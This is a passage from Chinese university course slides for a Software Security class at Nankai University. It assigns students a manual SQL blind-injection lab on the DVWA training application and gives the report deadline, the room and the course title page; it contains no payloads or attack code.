+Ø 题目：基于DVWA里的SQL盲注案例，实施手工盲注，参考课本，撰写实验报告。
+Ø 提示：请使用“实验报告模板.docx”。
+Ø DDL：一周（下周二中午12:00:00）
+Ø 津南实验楼A区204
+54 |
+
+## 第 55 页
+软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期
+
+### 表格 1
+
+|  |
+|---|
+| 软件安全
+Software Security
+李想
+lixiang@nankai.edu.cn
+南开大学密码与网络空间安全学院
+2025-2026学年第二学期 |
